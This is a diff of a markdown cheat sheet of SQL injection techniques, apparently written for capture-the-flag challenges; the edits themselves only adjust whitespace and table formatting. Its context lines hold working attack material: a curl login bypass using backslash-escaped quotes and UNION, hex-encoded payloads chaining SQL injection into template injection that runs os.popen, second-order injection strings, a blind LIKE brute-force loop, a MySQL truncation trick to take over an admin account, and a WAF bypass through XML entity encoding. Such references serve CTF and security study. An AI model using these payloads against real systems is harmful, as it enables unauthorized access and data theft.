@@ -3,6 +3,8 @@
 Comprehensive SQL injection techniques for challenges. For other server-side attacks (SSTI, SSRF, XXE, command injection, GraphQL), see [server-injection.md](server-injection.md).
 
 ## Table of Contents
+
+
 - [Backslash Escape Quote Bypass](#backslash-escape-quote-bypass)
 - [Hex Encoding for Quote Bypass](#hex-encoding-for-quote-bypass)
 - [Second-Order SQL Injection](#second-order-sql-injection)
@@ -34,6 +36,7 @@ Comprehensive SQL injection techniques for challenges. For other server-side att
 - [Quote-Adjacent UNION Keyword Filter Bypass](#quote-adjacent-union-keyword-filter-bypass)
 
 ## Backslash Escape Quote Bypass
+
 ```bash
 # Query: SELECT * FROM users WHERE username='$user' AND password='$pass'
 # With username=\: WHERE username='\' AND password='...'
@@ -42,6 +45,7 @@ curl -X POST http://target/login -d 'username=\&password=UNION SELECT value,2 FR
 ```
 
 ## Hex Encoding for Quote Bypass
+
 ```sql
 SELECT 0x6d656f77;  - Returns 'meow'
 - Combined with UNION for SSTI injection:
@@ -49,7 +53,9 @@ username=asd\&password=) union select 1, 0x7b7b73656c662e5f5f696e69745f5f7d7d#
 ```
 
 ## Second-Order SQL Injection
+
 **Pattern:** Inject SQL in username during registration, triggers on profile view.
+
 1. Register with malicious username: `' UNION select flag, CURRENT_TIMESTAMP from flags where 'a'='a`
 2. Login normally
 3. View profile → injected SQL executes in query using stored username
@@ -78,6 +84,7 @@ s.post("https://target.com/change-password", data={
 **Key insight:** Second-order SQLi occurs when input is safely stored but later retrieved and used in a new query without escaping. Look for registration→profile update flows, stored preferences used in queries, or any feature that reads back user-controlled data from the database.
 
 ## SQLi LIKE Character Brute-Force
+
 ```python
 password = ""
 for pos in range(length):
@@ -104,6 +111,7 @@ curl -X POST http://target/login -d 'login=admin&password=attacker123'
 ```
 
 **Why it works:**
+
 1. MySQL `VARCHAR(N)` truncates input to N characters on INSERT
 2. MySQL ignores trailing spaces in `=` comparisons (SQL standard PAD SPACE behavior)
 3. `"admin" + 50 spaces + "x"` truncates to `"admin" + spaces` → matches `"admin"`
@@ -112,6 +120,7 @@ curl -X POST http://target/login -d 'login=admin&password=attacker123'
 **Key insight:** MySQL's PAD SPACE collation means `"admin" = "admin     "` evaluates to true. Combined with silent `VARCHAR` truncation, registering with a space-padded username creates a second account that the application treats as the original admin. This bypasses registration duplicate checks that use `WHERE username = ?` (since the padded version isn't an exact match before truncation). Fixed in MySQL 8.0+ with `NO_PAD` collations.
 
 ## SQLi to SSTI Chain
+
 When SQLi result gets rendered in a template:
 ```python
 payload = "{{self.__init__.__globals__.__builtins__.__import__('os').popen('/readflag').read()}}"
@@ -120,23 +129,27 @@ hex_payload = '0x' + payload.encode().hex()
 ```
 
 ## MySQL information_schema.processList Trick
+
 ```sql
 SELECT info FROM information_schema.processList WHERE id=connection_id()
 SELECT substring(info, 315, 579) FROM information_schema.processList WHERE id=connection_id()
 ```
 
 ## WAF Bypass via XML Entity Encoding
+
 When SQL keywords (`UNION`, `SELECT`) are blocked by a WAF, encode them as XML hex character references. The XML parser decodes entities before the SQL engine processes the query:
 ```xml
 <storeId>
   1 &#x55;&#x4e;&#x49;&#x4f;&#x4e; &#x53;&#x45;&#x4c;&#x45;&#x43;&#x54; username &#x46;&#x52;&#x4f;&#x4d; users
 </storeId>
 ```
+
 This decodes to `1 UNION SELECT username FROM users` after XML processing.
 
 **Encoding reference:**
+
 | Keyword | XML Hex Entities |
-|-|-|
+| -|-|
 | UNION | `&#x55;&#x4e;&#x49;&#x4f;&#x4e;` |
 | SELECT | `&#x53;&#x45;&#x4c;&#x45;&#x43;&#x54;` |
 | FROM | `&#x46;&#x52;&#x4f;&#x4d;` |
